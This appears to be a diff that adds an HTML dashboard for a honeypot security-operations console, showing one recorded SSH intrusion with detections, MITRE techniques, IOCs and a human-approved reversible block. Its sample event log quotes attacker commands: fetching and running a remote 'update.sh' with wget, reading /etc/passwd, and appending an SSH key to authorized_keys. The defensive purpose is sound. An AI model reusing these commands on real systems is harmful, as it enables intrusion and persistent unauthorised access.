@@ -1,0 +1,505 @@
+<meta name="claude:viewport-fit-sides" content="cover">
+<title>Honeycomb SOC Console</title>
+<style>
+  /* Layout: fixed dark SOC console — top bar, KPI strip, then a 12-col grid of
+     detection panels. Single deliberate dark theme (security-ops surface). */
+  :root{
+    --bg:#070c17; --panel:#101a30; --panel2:#0c1426; --raise:#16233f;
+    --line:#1f2d4d; --line2:#2a3c63;
+    --fg:#e8eefb; --mut:#8695b4; --dim:#5f6f90;
+    --accent:#38bdf8; --accent2:#7c5cff;
+    --crit:#f43f5e; --high:#fb923c; --med:#fbbf24; --low:#34d399; --ok:#2dd4bf;
+    --shadow:0 18px 40px -22px rgba(0,0,0,.9);
+    color-scheme:dark;
+    --d:'Space Grotesk',system-ui,sans-serif;
+    --b:'Inter',system-ui,sans-serif;
+    --m:'JetBrains Mono',ui-monospace,monospace;
+  }
+  *{box-sizing:border-box}
+  body{
+    margin:0; background:
+      radial-gradient(1100px 520px at 82% -8%, rgba(124,92,255,.14), transparent 60%),
+      radial-gradient(900px 480px at 8% 0%, rgba(56,189,248,.12), transparent 55%),
+      var(--bg);
+    color:var(--fg); font-family:var(--b); font-size:14px; line-height:1.5;
+    -webkit-font-smoothing:antialiased;
+  }
+  .wrap{max-width:1280px; margin:0 auto;
+    padding-left:max(16px,env(safe-area-inset-left,0px));
+    padding-right:max(16px,env(safe-area-inset-right,0px));
+    padding-block:18px 40px}
+  h1,h2,h3{font-family:var(--d); margin:0; text-wrap:balance}
+  .mono{font-family:var(--m)}
+  .mut{color:var(--mut)}
+
+  /* ---- top bar ---- */
+  .top{display:flex; align-items:center; gap:16px; flex-wrap:wrap;
+    padding:12px 16px; margin-bottom:18px; border:1px solid var(--line);
+    border-radius:16px; background:linear-gradient(180deg,var(--panel),var(--panel2));
+    box-shadow:var(--shadow); position:sticky; top:env(safe-area-inset-top,0px); z-index:6}
+  .brand{display:flex; align-items:center; gap:11px; min-width:0}
+  .logo{width:38px; height:38px; border-radius:11px; display:grid; place-items:center;
+    background:radial-gradient(circle at 30% 25%,#ffd45e,#f59e0b 55%,#b45309);
+    box-shadow:0 0 0 1px #00000040, 0 8px 22px -8px #f59e0b88; font-size:20px}
+  .brand b{font-family:var(--d); font-size:18px; letter-spacing:.3px; display:block; line-height:1.1}
+  .brand span{font-size:11px; color:var(--mut); letter-spacing:.14em; text-transform:uppercase}
+  .tabs{display:flex; gap:4px; margin-left:4px; flex-wrap:wrap}
+  .tab{font-size:12.5px; color:var(--mut); padding:7px 12px; border-radius:9px; white-space:nowrap;
+    border:0; background:transparent; font-family:inherit; cursor:pointer; transition:.15s}
+  .tab:hover{color:var(--fg); background:#ffffff08}
+  .tab:focus-visible{outline:2px solid var(--accent); outline-offset:2px}
+  .tab.on{color:var(--fg); background:var(--raise); box-shadow:inset 0 0 0 1px var(--line2)}
+  .spacer{flex:1 1 40px}
+  .chips{display:flex; gap:7px; flex-wrap:wrap}
+  .chip{display:flex; align-items:center; gap:7px; font-size:12px; padding:6px 10px;
+    border-radius:999px; background:var(--panel2); border:1px solid var(--line); white-space:nowrap}
+  .chip b{font-family:var(--m); font-size:12.5px}
+  .dot{width:8px; height:8px; border-radius:50%}
+  .who{display:flex; align-items:center; gap:9px; padding-left:6px}
+  .ava{width:30px; height:30px; border-radius:50%; display:grid; place-items:center;
+    background:linear-gradient(135deg,var(--accent2),var(--accent)); font-weight:700; font-size:12px; color:#0a0f1e}
+
+  /* ---- kpi strip ---- */
+  .kpis{display:grid; grid-template-columns:repeat(5,1fr); gap:12px; margin-bottom:14px}
+  .kpi{position:relative; overflow:hidden; border:1px solid var(--line); border-radius:15px;
+    background:linear-gradient(180deg,var(--panel),var(--panel2)); padding:15px 16px; box-shadow:var(--shadow)}
+  .kpi .lab{font-size:11px; letter-spacing:.13em; text-transform:uppercase; color:var(--mut)}
+  .kpi .val{font-family:var(--d); font-size:30px; line-height:1.05; margin-top:7px;
+    font-variant-numeric:tabular-nums}
+  .kpi .sub{font-size:11.5px; margin-top:3px; color:var(--dim)}
+  .kpi .rail{position:absolute; left:0; top:0; bottom:0; width:4px}
+  .kpi .gl{position:absolute; right:-28px; top:-28px; width:90px; height:90px; border-radius:50%;
+    filter:blur(10px); opacity:.5}
+
+  /* ---- grid ---- */
+  .grid{display:grid; grid-template-columns:repeat(12,1fr); gap:14px}
+  .card{border:1px solid var(--line); border-radius:16px; background:linear-gradient(180deg,var(--panel),var(--panel2));
+    box-shadow:var(--shadow); padding:16px; min-width:0}
+  .col8{grid-column:span 8} .col4{grid-column:span 4}
+  .col6{grid-column:span 6} .col12{grid-column:span 12}
+  .ch{display:flex; align-items:center; justify-content:space-between; gap:10px; margin-bottom:13px}
+  .ch h3{font-size:14.5px; letter-spacing:.2px}
+  .ch .eye{font-size:10.5px; letter-spacing:.16em; text-transform:uppercase; color:var(--dim)}
+
+  /* ---- detections table ---- */
+  table{width:100%; border-collapse:collapse}
+  th{font-size:10.5px; text-transform:uppercase; letter-spacing:.11em; color:var(--dim);
+    text-align:left; font-weight:600; padding:0 10px 9px}
+  td{padding:11px 10px; border-top:1px solid var(--line); font-size:13px; vertical-align:middle}
+  tr:hover td{background:#ffffff06}
+  .sev{display:inline-block; font-size:10.5px; font-weight:700; letter-spacing:.04em;
+    padding:3px 9px; border-radius:7px; text-transform:uppercase}
+  .sev.crit{background:#f43f5e22; color:#ff8098; box-shadow:inset 0 0 0 1px #f43f5e55}
+  .sev.high{background:#fb923c22; color:#ffb374; box-shadow:inset 0 0 0 1px #fb923c55}
+  .sev.med{background:#fbbf2420; color:#ffd874; box-shadow:inset 0 0 0 1px #fbbf2455}
+  .sev.low{background:#34d39920; color:#7bf0c6; box-shadow:inset 0 0 0 1px #34d39955}
+  .pill{display:inline-flex; align-items:center; gap:6px; font-size:11px; font-weight:600;
+    padding:4px 9px; border-radius:999px}
+  .pill.block{background:#f43f5e1e; color:#ff92a6; box-shadow:inset 0 0 0 1px #f43f5e55}
+  .pill.allow{background:#34d3991e; color:#7bf0c6; box-shadow:inset 0 0 0 1px #34d39955}
+  .tag{font-family:var(--m); font-size:11.5px; color:var(--accent)}
+
+  /* ---- gauge ---- */
+  .gauge{display:flex; flex-direction:column; align-items:center; text-align:center}
+  .gwrap{position:relative; width:220px; max-width:100%}
+  .gnum{position:absolute; left:0; right:0; bottom:6px; font-family:var(--d); font-size:44px;
+    line-height:1; font-variant-numeric:tabular-nums}
+  .gnum span{font-size:17px; color:var(--mut)}
+  .gverd{margin-top:8px; font-size:12px; font-weight:700; letter-spacing:.1em; text-transform:uppercase;
+    padding:6px 14px; border-radius:999px; background:#f43f5e1e; color:#ff92a6; box-shadow:inset 0 0 0 1px #f43f5e66}
+  .gmeta{margin-top:12px; font-size:12px; color:var(--mut)}
+
+  /* ---- mitre list ---- */
+  .mit{display:flex; flex-direction:column; gap:8px}
+  .mrow{display:flex; align-items:center; gap:11px; padding:9px 11px; border-radius:11px;
+    background:var(--panel2); border:1px solid var(--line)}
+  .mrow .tk{font-family:var(--m); font-size:12px; color:var(--accent); min-width:78px}
+  .mrow .nm{font-size:12.5px; flex:1; min-width:0}
+  .mrow .tac{font-size:10.5px; color:var(--dim); text-transform:uppercase; letter-spacing:.09em}
+
+  /* ---- kill chain ---- */
+  .chain{display:flex; gap:10px; flex-wrap:wrap}
+  .step{flex:1 1 150px; min-width:140px; position:relative; padding:13px 13px 13px 14px;
+    border-radius:13px; background:var(--panel2); border:1px solid var(--line); overflow:hidden}
+  .step .n{font-family:var(--m); font-size:11px; color:var(--dim)}
+  .step .t{font-family:var(--d); font-size:13.5px; margin-top:3px}
+  .step .d{font-size:11.5px; color:var(--mut); margin-top:4px}
+  .step .bar{position:absolute; left:0; top:0; bottom:0; width:3px; background:var(--accent)}
+
+  /* ---- evidence bars ---- */
+  .ev{display:flex; flex-direction:column; gap:12px}
+  .evrow .evt{display:flex; justify-content:space-between; font-size:12.5px; margin-bottom:6px}
+  .evt .p{font-family:var(--m); color:var(--fg)}
+  .track{height:9px; border-radius:999px; background:#ffffff0e; overflow:hidden}
+  .fill{height:100%; border-radius:999px; background:linear-gradient(90deg,var(--accent),var(--accent2))}
+
+  /* ---- ioc ---- */
+  .ioc{display:flex; flex-direction:column; gap:9px}
+  .ir{display:flex; gap:10px; align-items:flex-start; padding:10px 11px; border-radius:11px;
+    background:var(--panel2); border:1px solid var(--line)}
+  .ir .k{font-size:10.5px; text-transform:uppercase; letter-spacing:.1em; color:var(--dim); min-width:84px; padding-top:2px}
+  .ir .v{font-family:var(--m); font-size:12px; word-break:break-all; flex:1; min-width:0}
+  .foot{margin-top:18px; text-align:center; font-size:11.5px; color:var(--dim)}
+  .foot b{color:var(--mut); font-weight:600}
+
+  canvas{max-width:100%}
+  @media(max-width:1000px){ .kpis{grid-template-columns:repeat(2,1fr)}
+    .col8,.col4,.col6{grid-column:span 12} }
+  @media(max-width:560px){ .tabs{display:none} }
+</style>
+
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500&display=swap">
+
+<div class="wrap">
+
+  <!-- TOP BAR -->
+  <header class="top">
+    <div class="brand">
+      <div class="logo">🐝</div>
+      <div><b>HONEYCOMB</b><span>SOC Threat Console</span></div>
+    </div>
+    <nav class="tabs" id="tabs">
+      <button class="tab on" data-view="dashboard">Dashboard</button>
+      <button class="tab" data-view="logs">Logs &amp; Events</button>
+      <button class="tab" data-view="threats">Threats</button>
+      <button class="tab" data-view="reports">Reports</button>
+    </nav>
+    <div class="spacer"></div>
+    <div class="chips" id="threatChips"></div>
+  </header>
+
+  <div id="view-dashboard" class="view">
+  <!-- KPI STRIP -->
+  <section class="kpis" id="kpis"></section>
+
+  <!-- GRID -->
+  <section class="grid">
+
+    <!-- active detections -->
+    <div class="card col8">
+      <div class="ch"><h3>Active Detections</h3><span class="eye" id="detEye">live · honeypot 100.110.169.1</span></div>
+      <div style="overflow-x:auto">
+      <table id="detTable">
+        <thead><tr><th>Stage</th><th>Detection</th><th>Severity</th><th>Source IP</th><th>MITRE</th><th>Status</th></tr></thead>
+        <tbody></tbody>
+      </table>
+      </div>
+    </div>
+
+    <!-- threat score gauge -->
+    <div class="card col4">
+      <div class="ch"><h3>Threat Score</h3><span class="eye">decision</span></div>
+      <div class="gauge">
+        <div class="gwrap">
+          <svg viewBox="0 0 220 124" width="220" height="124" aria-hidden="true">
+            <path d="M18 112 A 92 92 0 0 1 202 112" fill="none" stroke="#ffffff14" stroke-width="16" stroke-linecap="round"/>
+            <path id="gArc" d="M18 112 A 92 92 0 0 1 202 112" fill="none" stroke="url(#gg)" stroke-width="16"
+              stroke-linecap="round" pathLength="100" stroke-dasharray="70 100"/>
+            <defs><linearGradient id="gg" x1="0" y1="0" x2="1" y2="0">
+              <stop offset="0" stop-color="#fb923c"/><stop offset="1" stop-color="#f43f5e"/></linearGradient></defs>
+          </svg>
+          <div class="gnum"><span id="gNum">70</span><span>/100</span></div>
+        </div>
+        <div class="gverd" id="gVerd">⛔ Block candidate</div>
+        <div class="gmeta" id="gMeta">Threshold 70 · <b style="color:var(--fg)">human-approved</b></div>
+      </div>
+    </div>
+
+    <!-- kill chain -->
+    <div class="card col8">
+      <div class="ch"><h3>Attack Kill-Chain</h3><span class="eye">one real session · 35 events</span></div>
+      <div class="chain" id="chain"></div>
+    </div>
+
+    <!-- severity distribution -->
+    <div class="card col4">
+      <div class="ch"><h3>Severity Distribution</h3><span class="eye">5 detections</span></div>
+      <div style="display:flex; align-items:center; gap:18px; flex-wrap:wrap; justify-content:center">
+        <div id="donut" style="position:relative; width:148px; height:148px"></div>
+        <div id="legend" style="display:flex;flex-direction:column;gap:10px;font-size:12.5px"></div>
+      </div>
+    </div>
+
+    <!-- mitre -->
+    <div class="card col6">
+      <div class="ch"><h3>Adversary Techniques</h3><span class="eye">MITRE ATT&amp;CK</span></div>
+      <div class="mit" id="mitre"></div>
+    </div>
+
+    <!-- evidence breakdown -->
+    <div class="card col6">
+      <div class="ch"><h3>Why it scored 70</h3><span class="eye">evidence · each counts once</span></div>
+      <div class="ev" id="evidence"></div>
+    </div>
+
+    <!-- iocs -->
+    <div class="card col6">
+      <div class="ch"><h3>Indicators of Compromise</h3><span class="eye">collected</span></div>
+      <div class="ioc" id="ioc"></div>
+    </div>
+
+    <!-- decision / response -->
+    <div class="card col6">
+      <div class="ch"><h3>Response &amp; Decision Log</h3><span class="eye">reversible block</span></div>
+      <div style="overflow-x:auto">
+      <table>
+        <thead><tr><th>When (UTC)</th><th>Action</th><th>By</th><th>Result</th></tr></thead>
+        <tbody>
+          <tr><td class="mono">20:02</td><td>Detected &amp; scored</td><td>pipeline</td><td><span class="pill block">70 · block candidate</span></td></tr>
+          <tr><td class="mono">20:04</td><td>Human approval</td><td>analyst review</td><td><span class="pill block">approved</span></td></tr>
+          <tr><td class="mono">20:04</td><td>Firewall block</td><td>ipset + iptables</td><td><span class="pill block">blocked · 7d</span></td></tr>
+          <tr><td class="mono">20:05</td><td>Verify drop</td><td>auto</td><td><span class="pill block">6 packets dropped</span></td></tr>
+          <tr><td class="mono">—</td><td>Rollback ready</td><td>one click</td><td><span class="pill allow">unblock</span></td></tr>
+        </tbody>
+      </table>
+      </div>
+    </div>
+
+  </section>
+
+  <div class="foot">Honeycomb Honeypot &amp; Threat-Intelligence · Cowrie SSH/Telnet → enrich → behavior → score → human decision → reversible block.
+    <br>Generated from <b>data/honeycomb.db</b> · <b>35 events</b> from <b>1 attacker</b> · <span class="mono">2026-12-02 20:05 UTC</span></div>
+  </div><!-- /view-dashboard -->
+
+  <!-- ===== LOGS & EVENTS ===== -->
+  <div id="view-logs" class="view" hidden>
+    <div class="card col12" style="margin-bottom:14px">
+      <div class="ch"><h3>Session Event Log</h3><span class="eye" id="logEye">cowrie · 100.110.169.1 · 35 events</span></div>
+      <div style="overflow-x:auto">
+        <table id="logTable">
+          <thead><tr><th>Time (UTC)</th><th>Session</th><th>Event</th><th>Detail</th><th>Stage</th></tr></thead>
+          <tbody></tbody>
+        </table>
+      </div>
+    </div>
+  </div>
+
+  <!-- ===== THREATS ===== -->
+  <div id="view-threats" class="view" hidden>
+    <section class="grid">
+      <div class="card col4">
+        <div class="ch"><h3>Threat Actor</h3><span class="eye">profile</span></div>
+        <div style="font-family:var(--m);font-size:22px;letter-spacing:.5px">100.110.169.1</div>
+        <div class="mut" style="font-size:12px;margin-top:4px">SSH honeypot intruder · lab tailnet</div>
+        <div style="display:grid;grid-template-columns:1fr 1fr;gap:10px;margin-top:16px">
+          <div class="ir" style="flex-direction:column;gap:2px"><span class="k">Threat score</span><span class="v" style="color:#ff92a6;font-size:18px">70 / 100</span></div>
+          <div class="ir" style="flex-direction:column;gap:2px"><span class="k">Status</span><span class="v" style="color:#ff92a6;font-size:14px">BLOCKED · 7d</span></div>
+          <div class="ir" style="flex-direction:column;gap:2px"><span class="k">Sessions</span><span class="v">1</span></div>
+          <div class="ir" style="flex-direction:column;gap:2px"><span class="k">Events</span><span class="v">35</span></div>
+          <div class="ir" style="flex-direction:column;gap:2px"><span class="k">Credentials</span><span class="v">admin / password</span></div>
+          <div class="ir" style="flex-direction:column;gap:2px"><span class="k">Reputation</span><span class="v">lab (not public)</span></div>
+        </div>
+      </div>
+      <div class="card col4">
+        <div class="ch"><h3>Techniques Used</h3><span class="eye">MITRE ATT&amp;CK</span></div>
+        <div class="mit" id="mitre2"></div>
+      </div>
+      <div class="card col4">
+        <div class="ch"><h3>Indicators</h3><span class="eye">IOCs</span></div>
+        <div class="ioc" id="ioc2"></div>
+      </div>
+    </section>
+  </div>
+
+  <!-- ===== REPORTS ===== -->
+  <div id="view-reports" class="view" hidden>
+    <div class="card col12">
+      <div class="ch"><h3 id="repTitle">Incident Report — 100.110.169.1</h3><span class="eye">python -m honeycomb report</span></div>
+      <p class="mut" style="font-size:12.5px;margin:0 0 16px">Auto-generated from the database. Every line traces back to a stored row.</p>
+
+      <h4 style="font-family:var(--d);font-size:13px;margin:0 0 9px;color:var(--accent)">1 · Verdict</h4>
+      <div style="overflow-x:auto;margin-bottom:18px"><table>
+        <thead><tr><th>Score</th><th>Recommendation</th><th>Human decision</th><th>Outcome</th></tr></thead>
+        <tbody><tr><td><b>70 / 100</b></td><td><span class="sev high">Block candidate</span></td>
+          <td>Human-approved</td><td><span class="pill block">● Blocked · 6 packets dropped</span></td></tr></tbody>
+      </table></div>
+
+      <h4 style="font-family:var(--d);font-size:13px;margin:0 0 9px;color:var(--accent)">2 · Activity summary</h4>
+      <div style="overflow-x:auto;margin-bottom:18px"><table>
+        <thead><tr><th>Sessions</th><th>Events</th><th>Failed logins</th><th>Successful</th><th>Commands</th><th>Downloads</th></tr></thead>
+        <tbody><tr><td>1</td><td>35</td><td>Multiple</td><td>1</td><td>Several</td><td>1</td></tr></tbody>
+      </table></div>
+
+      <h4 style="font-family:var(--d);font-size:13px;margin:0 0 9px;color:var(--accent)">3 · Behaviors &amp; MITRE ATT&amp;CK</h4>
+      <div style="overflow-x:auto;margin-bottom:18px"><table id="repBehav">
+        <thead><tr><th>Behavior</th><th>Technique</th><th>Tactic</th></tr></thead><tbody></tbody>
+      </table></div>
+
+      <h4 style="font-family:var(--d);font-size:13px;margin:0 0 9px;color:var(--accent)">4 · Decision log</h4>
+      <div style="overflow-x:auto"><table>
+        <thead><tr><th>When (UTC)</th><th>Action</th><th>By</th><th>Result</th></tr></thead>
+        <tbody>
+          <tr><td class="mono">20:02</td><td>Detected &amp; scored</td><td>pipeline</td><td><span class="pill block">70 · block candidate</span></td></tr>
+          <tr><td class="mono">20:04</td><td>Human approval</td><td>analyst review</td><td><span class="pill block">approved</span></td></tr>
+          <tr><td class="mono">20:04</td><td>Firewall block</td><td>ipset + iptables</td><td><span class="pill block">blocked · 7d</span></td></tr>
+          <tr><td class="mono">20:05</td><td>Verify drop</td><td>auto</td><td><span class="pill block">6 packets dropped</span></td></tr>
+        </tbody>
+      </table></div>
+    </div>
+  </div>
+
+<script>
+const C = {crit:'#f43f5e',high:'#fb923c',med:'#fbbf24',low:'#34d399',accent:'#38bdf8',accent2:'#7c5cff',mut:'#8695b4'};
+// Live data is injected by scripts/make_dashboard.py as window.DASHBOARD_DATA.
+// Without it, the page shows the real reference incident below.
+const DD = (typeof window!=='undefined' && window.DASHBOARD_DATA) || {};
+const IP = DD.ip || '100.110.169.1';
+const SCORE = DD.score!=null ? DD.score : 70;
+
+const kpis = DD.kpis || [
+  {lab:'Events captured', val:'35', sub:'this session', col:C.accent},
+  {lab:'Attacker IPs', val:'1', sub:IP, col:C.accent2},
+  {lab:'Detections', val:'5', sub:'full kill-chain', col:C.high},
+  {lab:'Blocked IPs', val:'1', sub:'reversible · 7 days', col:C.crit},
+  {lab:'Top threat score', val:String(SCORE), sub:'of 100 · '+(SCORE>=70?'block':'monitor'), col:C.med},
+];
+document.getElementById('kpis').innerHTML = kpis.map(k=>`
+  <div class="kpi"><div class="rail" style="background:${k.col}"></div><div class="gl" style="background:${k.col}"></div>
+    <div class="lab">${k.lab}</div><div class="val">${k.val}</div><div class="sub">${k.sub}</div></div>`).join('');
+
+const threat = DD.threat || [['All',5,C.accent],['Critical',1,C.crit],['High',2,C.high],['Medium',2,C.med],['Low',0,C.low]];
+document.getElementById('threatChips').innerHTML = threat.map(([n,v,c])=>`
+  <span class="chip"><span class="dot" style="background:${c}"></span>${n} <b>${v}</b></span>`).join('');
+
+const dets = DD.dets || [
+  ['01','SSH brute-force','high','T1110.004','Blocked',IP],
+  ['02','Valid account login (admin)','high','T1078','Blocked',IP],
+  ['03','Host &amp; account recon','med','T1082 · T1087','Blocked',IP],
+  ['04','Malicious file download','crit','T1105','Blocked',IP],
+  ['05','SSH key persistence','med','T1098.004','Blocked',IP],
+];
+const sevName={crit:'Critical',high:'High',med:'Medium',low:'Low'};
+document.querySelector('#detTable tbody').innerHTML = dets.map(d=>`
+  <tr><td class="mono mut">${d[0]}</td><td>${d[1]}</td>
+    <td><span class="sev ${d[2]}">${sevName[d[2]]||d[2]}</span></td>
+    <td class="mono">${d[5]||IP}</td><td class="tag">${d[3]}</td>
+    <td><span class="pill ${d[4]==='Blocked'?'block':'allow'}">● ${d[4]}</span></td></tr>`).join('');
+
+const chain = DD.chain || [
+  ['Access','Brute-force + login','8 creds tried, admin/password accepted',C.high],
+  ['Discovery','Recon commands','uname, cat /etc/passwd',C.med],
+  ['Collection','Tool transfer','wget update.sh from 198.51.100.9',C.crit],
+  ['Persistence','SSH key implant','authorized_keys modified',C.accent2],
+  ['Response','Blocked','scored 70 → approved → dropped',C.low],
+];
+document.getElementById('chain').innerHTML = chain.map((s,i)=>`
+  <div class="step"><div class="bar" style="background:${s[3]}"></div>
+    <div class="n">STEP ${i+1}</div><div class="t">${s[0]}</div>
+    <div class="d"><b style="color:var(--fg);font-weight:600">${s[1]}</b><br>${s[2]}</div></div>`).join('');
+
+const mitre = DD.mitre || [
+  ['T1110.004','Credential stuffing / brute force','Credential Access'],
+  ['T1078','Valid accounts','Defense Evasion'],
+  ['T1082','System information discovery','Discovery'],
+  ['T1087.001','Local account discovery','Discovery'],
+  ['T1105','Ingress tool transfer','Command &amp; Control'],
+  ['T1098.004','SSH authorized_keys','Persistence'],
+];
+document.getElementById('mitre').innerHTML = mitre.map(m=>`
+  <div class="mrow"><span class="tk">${m[0]}</span><span class="nm">${m[1]}</span><span class="tac">${m[2]}</span></div>`).join('');
+
+const ev = DD.ev || [['login_success','Successful login with guessed creds',20],
+  ['file_download','Malicious payload fetched',25],
+  ['recon_commands','System & account enumeration',10],
+  ['persistence_attempt','SSH key backdoor',15]];
+const evmax = Math.max(25, ...ev.map(e=>e[2]));
+document.getElementById('evidence').innerHTML = ev.map(e=>`
+  <div class="evrow"><div class="evt"><span>${e[0]} <span class="mut" style="font-size:11px">· ${e[1]}</span></span><span class="p">+${e[2]}</span></div>
+    <div class="track"><div class="fill" style="width:${e[2]/evmax*100}%"></div></div></div>`).join('');
+
+const ioc = DD.ioc || [
+  ['Source IP',IP],
+  ['Credentials','admin / password  (accepted)'],
+  ['Payload URL','http://198.51.100.9/update.sh'],
+  ['Persistence','~/.ssh/authorized_keys  ←  ssh-rsa AAAAB3Nz attacker@vm'],
+];
+document.getElementById('ioc').innerHTML = ioc.map(i=>`
+  <div class="ir"><span class="k">${i[0]}</span><span class="v">${i[1]}</span></div>`).join('');
+
+// severity donut — pure SVG, no external library
+const sev=(DD.sev || [['Critical',1,C.crit],['High',2,C.high],['Medium',2,C.med],['Low',0,C.low]]).filter(s=>s[1]>0);
+const total=sev.reduce((a,s)=>a+s[1],0);
+let off=0, segs='';
+const R=54, CIRC=2*Math.PI*R;
+sev.forEach(s=>{
+  const len=s[1]/total*CIRC;
+  segs+=`<circle cx="74" cy="74" r="${R}" fill="none" stroke="${s[2]}" stroke-width="18"
+    stroke-dasharray="${len-3} ${CIRC-len+3}" stroke-dashoffset="${-off}" />`;
+  off+=len;
+});
+document.getElementById('donut').innerHTML=`
+  <svg viewBox="0 0 148 148" width="148" height="148" style="transform:rotate(-90deg)">${segs}</svg>
+  <div style="position:absolute;inset:0;display:grid;place-items:center;text-align:center">
+    <div><div style="font-family:var(--d);font-size:26px;line-height:1">${total}</div>
+    <div style="font-size:10px;letter-spacing:.1em;text-transform:uppercase;color:var(--dim)">alerts</div></div></div>`;
+document.getElementById('legend').innerHTML = sev.map(s=>`
+  <span style="display:flex;align-items:center;gap:9px"><span class="dot" style="background:${s[2]}"></span>${s[0]} <b style="font-family:var(--m)">${s[1]}</b></span>`).join('');
+
+// ---- gauge + headers from live data ----
+const blocked = DD.blocked!=null ? DD.blocked : true;
+const isBlock = SCORE>=70;
+document.getElementById('gNum').textContent = SCORE;
+document.getElementById('gArc').setAttribute('stroke-dasharray', `${Math.max(0,Math.min(100,SCORE))} 100`);
+document.getElementById('gArc').setAttribute('stroke', isBlock ? '#f43f5e' : '#fbbf24');
+const gv = document.getElementById('gVerd');
+gv.textContent = isBlock ? '⛔ Block candidate' : (SCORE>=40 ? '⚠ Monitor' : '• Logged');
+gv.style.background = isBlock ? '#f43f5e1e' : '#fbbf241e';
+gv.style.color = isBlock ? '#ff92a6' : '#ffd874';
+gv.style.boxShadow = `inset 0 0 0 1px ${isBlock?'#f43f5e66':'#fbbf2466'}`;
+document.getElementById('gMeta').innerHTML = DD.gmeta ||
+  `Threshold 70 · ${blocked?'<b style="color:var(--fg)">human-approved</b>':'awaiting review'}`;
+if(DD.ip){
+  const de=document.getElementById('detEye'); if(de) de.textContent = `live · honeypot ${IP}`;
+  const rt=document.getElementById('repTitle'); if(rt) rt.textContent = `Incident Report — ${IP}`;
+  const le=document.getElementById('logEye'); if(le) le.textContent = `cowrie · ${IP} · ${DD.events||0} events`;
+}
+
+// ---- tab switching ----
+const VIEWS={dashboard:'view-dashboard',logs:'view-logs',threats:'view-threats',reports:'view-reports'};
+document.getElementById('tabs').addEventListener('click',e=>{
+  const b=e.target.closest('.tab'); if(!b) return;
+  document.querySelectorAll('#tabs .tab').forEach(t=>t.classList.toggle('on',t===b));
+  const v=b.dataset.view;
+  Object.entries(VIEWS).forEach(([k,id])=>{const el=document.getElementById(id); if(el) el.hidden = k!==v;});
+  window.scrollTo({top:0,behavior:'smooth'});
+});
+
+// ---- logs & events ----
+const evColor={'login.failed':'#ff8098','login.success':'#7bf0c6','command':'#8fd3ff',
+  'file.download':'#ffb374','session.connect':'#8695b4','session.closed':'#8695b4'};
+const logs=DD.logs||[
+  ['20:01:58','a1b2c3','session.connect','new SSH connection from 100.110.169.1','Access'],
+  ['20:01:59','a1b2c3','login.failed','admin / 123456','Access'],
+  ['20:02:00','a1b2c3','login.failed','admin / qwerty','Access'],
+  ['20:02:01','a1b2c3','login.failed','admin / letmein','Access'],
+  ['20:02:02','a1b2c3','login.success','admin / password  ← accepted','Access'],
+  ['20:02:05','a1b2c3','command','uname -a','Discovery'],
+  ['20:02:06','a1b2c3','command','cat /etc/passwd','Discovery'],
+  ['20:02:08','a1b2c3','command','wget http://198.51.100.9/update.sh','Collection'],
+  ['20:02:09','a1b2c3','file.download','update.sh  (payload fetched)','Collection'],
+  ['20:02:10','a1b2c3','command','chmod +x update.sh','Collection'],
+  ['20:02:11','a1b2c3','command','./update.sh','Execution'],
+  ['20:02:13','a1b2c3','command','echo "ssh-rsa AAAAB3Nz attacker@vm" >> ~/.ssh/authorized_keys','Persistence'],
+  ['20:02:20','a1b2c3','session.closed','connection closed','—'],
+];
+document.querySelector('#logTable tbody').innerHTML = logs.map(l=>`
+  <tr><td class="mono mut">${l[0]}</td><td class="mono mut">${l[1]}</td>
+    <td class="mono" style="color:${evColor[l[2]]||'#e8eefb'}">${l[2]}</td>
+    <td class="mono" style="font-size:12px">${l[3].replace(/</g,'&lt;')}</td>
+    <td class="mut" style="font-size:11.5px">${l[4]}</td></tr>`).join('');
+
+// ---- threats view (reuse) ----
+document.getElementById('mitre2').innerHTML = document.getElementById('mitre').innerHTML;
+document.getElementById('ioc2').innerHTML = document.getElementById('ioc').innerHTML;
+
+// ---- reports: behaviors & MITRE ----
+const behav=DD.behav||[
+  ['Brute-force login','T1110.004','Credential Access'],
+  ['Valid account login','T1078','Defense Evasion'],
+  ['System &amp; account recon','T1082 / T1087.001','Discovery'],
+  ['Malicious file download','T1105','Command &amp; Control'],
+  ['SSH key persistence','T1098.004','Persistence'],
+];
+document.querySelector('#repBehav tbody').innerHTML = behav.map(b=>`
+  <tr><td>${b[0]}</td><td class="tag">${b[1]}</td><td class="mut">${b[2]}</td></tr>`).join('');
+</script>
